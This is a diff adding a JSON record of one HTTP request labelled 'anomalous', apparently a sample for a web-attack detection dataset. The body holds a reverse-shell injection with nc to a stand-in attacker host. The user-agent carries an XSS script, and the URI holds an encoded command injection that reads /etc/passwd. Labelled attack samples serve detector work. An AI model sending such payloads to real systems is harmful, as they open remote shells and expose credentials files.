@@ -1,0 +1,24 @@
+{
+  "body_length": 41,
+  "body": "input=; nc -e /bin/sh attacker.com 4444 &",
+  "request_id": "req_17218010_1767300555917000",
+  "headers": {
+    "host": "localhost",
+    "cookie": "",
+    "content-type": "application/x-www-form-urlencoded",
+    "cache-control": "",
+    "accept": "*/*",
+    "content-length": "41",
+    "user-agent": "<script>alert('xss')</script>",
+    "connection": "close",
+    "pragma": "",
+    "accept-encoding": "",
+    "accept-language": "",
+    "accept-charset": ""
+  },
+  "client_ip": "172.18.0.10",
+  "timestamp": "2026-01-01 20:49:15",
+  "method": "POST",
+  "uri": "/api/execute?cmd=whoami%27%20%7C%20%27cat%20%2Fetc%2Fpasswd%27%20%23&token=bypass",
+  "classification": "anomalous"
+}
